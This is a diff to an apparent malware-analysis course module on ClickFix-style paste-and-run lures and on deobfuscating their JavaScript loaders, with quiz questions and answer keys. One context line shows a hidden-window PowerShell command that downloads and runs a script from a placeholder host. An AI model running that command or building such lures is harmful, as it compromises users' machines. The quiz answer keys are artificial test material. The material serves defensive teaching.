@@ -76,7 +76,7 @@ After it you will be able to turn an obfuscated loader into the exact string it 
 ### The lure: a human check that asks you to run something
 
 A **paste-and-run lure** (reported as ClickFix, ClearFake and FileFix, among other names, from 2024 on) is a fake verification or error box drawn by JavaScript on a page the victim already trusts. Its steps:
-1. **Copy.** A click on the box (the checkbox, a "Fix it" button) runs \`navigator.clipboard.writeText(cmd)\`. Browsers only let a page write the clipboard while the user is interacting with it, and the older \`document.execCommand('copy')\` needs a click in every browser, which is why every lure has something to click.
+1. **Copy.** A click on the box (the checkbox, a "Fix it" button) runs \`navigator.clipboard.writeText(cmd)\`. Firefox and Safari only let a page write the clipboard during a user action, Chromium browsers allow it from a focused page, and the older \`document.execCommand('copy')\` needs a click everywhere. Lures put the copy behind a click anyway, so it works in every browser and the user does not notice the clipboard changing.
 2. **Instruct.** The box tells the user to press **Windows + R** (the Run dialog), **Ctrl + V**, **Enter**. Variants send the user to **Windows + X, then I** (Terminal or PowerShell), to File Explorer's **address bar** (the FileFix variant), or to Terminal on a Mac.
 3. **Run.** Windows runs whatever was pasted, as the user, with no download and no file opened.
 
@@ -179,7 +179,7 @@ With 12 strings, n = 0x2f (47) and offset 0x10: R = 47 mod 12 = 11, and \`_0x3f(
 
 \`\`\`
 $ js-beautify -x fc.js | sed -n 2p | grep -o "'[^']*'" | cat -n | sed -n 5p
-     5	'Edg/'
+     5	'Firefox/'
 \`\`\`
 
 A common mistake is to apply the offset and forget the rotation (you read the string R places too early), or the reverse. Check yourself with a call whose answer is obvious from context: \`navigator[_0x3f(x)]\` must be a navigator property.
@@ -188,7 +188,7 @@ A common mistake is to apply the offset and forget the rotation (you read the st
 
 \`\`\`
 function _0x9c(b, k) { var p = atob(b)['split'](','), s = ''; for (...) s += String['fromCharCode'](parseInt(p[i], 0xa) - k); return s; }
-var cmd = isEdge ? _0x9c(_0x3f(0x19), 0xc) : _0x9c(_0x3f(0x1a), 0x4);
+var cmd = isFirefox ? _0x9c(_0x3f(0x1a), 0x4) : _0x9c(_0x3f(0x19), 0xc);
 \`\`\`
 
 Each blob is Base64 of comma-separated numbers, and each number is a character code plus k. Decode the blob with the k of **its own** branch: with the other k you get bytes that are not text, and decode says so. Then decide which branch the victim got from the condition's strings and the victim's evidence (here, the User-Agent in the proxy log), never from which blob comes first.
@@ -211,15 +211,15 @@ powershell -w h -c "iex (irm 'https://cfg.formcheck.example/s')" # OK
           credit: "Figure authored for this course.",
         },
         checkpoint: {
-          question: "A loader's ternary is `isEdge ? f(A, 0x1f) : f(B, 0x17)`. You decode blob A with `decode 'from-base64 | charcode -23'` and get hex bytes and a 'not text' note. What is the most likely reason?",
+          question: "A loader's ternary is `isFirefox ? f(A, 0x1b) : f(B, 0x13)`. You decode blob A with `decode 'from-base64 | charcode -19'` and get hex bytes and a 'not text' note. What is the most likely reason?",
           options: [
             "Blob A is encrypted with a key that is not in the script",
-            "Blob A belongs to the 0x1f branch, so its offset is 31, not 23",
+            "Blob A belongs to the 0x1b branch, so its offset is 27, not 19",
             "decode cannot read Base64 that was hex-escaped in the source",
-            "charcode needs base 16 because the script writes 0x1f",
+            "charcode needs base 16 because the script writes 0x1b",
           ],
           answer: 1,
-          explanation: "Each blob is decoded with its own branch's offset: A goes with 0x1f (31), so subtracting 23 leaves every code 8 too high and the bytes are not text. Nothing suggests encryption: the decoder function in the script is all the key there is. Hex escapes were already removed by -x or unescape before you copied the blob. The base option is about how the numbers inside the blob are written (decimal here, parseInt with 0xa), not about how the script writes its offset.",
+          explanation: "Each blob is decoded with its own branch's offset: A goes with 0x1b (27), so subtracting 19 leaves every code 8 too high and the bytes are not text. Nothing suggests encryption: the decoder function in the script is all the key there is. Hex escapes were already removed by -x or unescape before you copied the blob. The base option is about how the numbers inside the blob are written (decimal here, parseInt with 0xa), not about how the script writes its offset.",
         },
       },
       {
@@ -240,12 +240,12 @@ powershell -w h -c "iex (irm 'https://cfg.formcheck.example/s')" # OK
           { id: "a", left: "Everything on one 9,000-character line", right: "js-beautify file.js" },
           { id: "b", left: "'\\x63\\x6c\\x69\\x63\\x6b' in a string literal", right: "js-beautify -x, or decode unescape" },
           { id: "c", left: "atob('MTQzLDE0Miw...')", right: "decode from-base64" },
-          { id: "d", left: "String.fromCharCode(parseInt(p[i], 0xa) - 0x1f)", right: "decode 'charcode -31'" },
-          { id: "e", left: "[char]($_ -bxor 0x4d) over a byte array", right: "decode 'xor 0x4d'" },
-          { id: "f", left: "a push(shift()) loop run 0x1d6 times over the array", right: "arithmetic: written index = (i - offset + n mod L) mod L" },
-          { id: "g", left: "ua.indexOf(_0x4a2c(0x19)) !== -1 ? f(A, 0x1f) : f(B, 0x17)", right: "resolve the strings, then check the victim's User-Agent" },
+          { id: "d", left: "String.fromCharCode(parseInt(p[i], 0xa) - 0x1b)", right: "decode 'charcode -27'" },
+          { id: "e", left: "[char]($_ -bxor 0x5c) over a byte array", right: "decode 'xor 0x5c'" },
+          { id: "f", left: "a push(shift()) loop run 0x1f4 times over the array", right: "arithmetic: written index = (i - offset + n mod L) mod L" },
+          { id: "g", left: "ua.indexOf(_0x1c7e(0x0b)) !== -1 ? f(A, 0x1b) : f(B, 0x13)", right: "resolve the strings, then check the victim's User-Agent" },
         ],
-        explanation: "Each layer has its own inverse. Formatting only adds whitespace; -x or unescape turns printable escapes back into characters; Base64 and XOR have direct recipe steps; charCode arithmetic is From Charcode with the offset subtracted (0x1f is 31). A rotated array is not decoded, it is computed: the rotation count modulo the length, and the accessor's offset. A branch is decided by evidence about the victim, never by the order the blobs appear in.",
+        explanation: "Each layer has its own inverse. Formatting only adds whitespace; -x or unescape turns printable escapes back into characters; Base64 and XOR have direct recipe steps; charCode arithmetic is From Charcode with the offset subtracted (0x1b is 27). A rotated array is not decoded, it is computed: the rotation count modulo the length, and the accessor's offset. A branch is decided by evidence about the victim, never by the order the blobs appear in.",
         xp: 40,
       },
       PASTE_TRAP_M1,
